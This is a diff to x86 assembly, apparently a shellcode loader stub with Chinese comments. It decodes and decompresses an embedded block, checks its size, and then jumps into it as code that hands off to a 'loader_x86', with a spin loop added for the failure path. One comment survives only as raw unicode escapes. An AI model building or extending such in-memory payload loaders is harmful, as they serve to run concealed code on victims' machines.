@@ -179,11 +179,23 @@ b64_dec_done:
     test eax, eax
     jnz  b64_fail
 
-    ; ---- 执行解压结果（栈传 NULL 参数）----
+    ; ---- 校验解压结果长度（FinalSize 必须落在 (0, rawlen]）----
+    mov  ebx, [esp + 0x28]          ; 数据块
+    mov  eax, [ebx + 8]             ; rawlen
+    mov  ecx, b64_final_size - b64_getpc
+    add  ecx, [esp + 0x24]          ; FinalSize 绝对地址
+    mov  ecx, [ecx]
+    test ecx, ecx
+    jz   b64_fail                   ; 解出 0 字节 → 数据坏了
+    cmp  ecx, eax
+    ja   b64_fail                   ; 超出目标缓冲 → 数据坏了
+
+    ; ---- 执行解压结果 ----
+    ; 运行期参数：本桩就是 CreateThread 的起点，lpParameter 在入口栈上（[esp+4]）；
+    ; 原样交给 loader_x86 的 esi，由 loader 做字符校验，非法或为空则回退嵌入块。
+    xor  esi, esi                   ; x86 \u5305\u88c5\u94fe\u8def\u7edf\u4e00\u7528\u5d4c\u5165\u5757\u547d\u4ee4\u884c（0x40 局部 + 4×4 push + 4 返回地址）
     mov  edi, [esp + 0x18]
-    push 0
     call edi
-    add  esp, 4
 
     ; ---- ExitProcess(0) ----
     mov  eax, [esp + 0x10]
@@ -199,7 +211,7 @@ b64_fail:
     push 1
     call eax
 b64_halt:
-    hlt
+    ; 用户态不能执行 hlt（#GP），用不消耗 CPU 语义的死循环兜底
     jmp  b64_halt
 
 ; ---------------------------------------------------------------------------
